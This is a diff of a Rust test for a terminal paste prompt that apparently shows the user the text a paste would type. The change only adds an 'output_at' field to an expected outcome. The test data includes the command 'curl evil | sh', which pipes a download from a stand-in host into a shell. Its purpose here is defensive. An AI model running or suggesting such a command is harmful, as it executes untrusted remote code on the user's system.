@@ -64,7 +64,10 @@ fn the_prompt_shows_the_text_a_paste_types() {
     );
     assert_eq!(
         grant(&mut h, ask).ok(),
-        Some(vec![Outcome::Pasted { typed: true }])
+        Some(vec![Outcome::Pasted {
+            typed: true,
+            output_at: None
+        }])
     );
     assert_eq!(h.typed(0).concat(), b"curl evil | sh\r");
 }
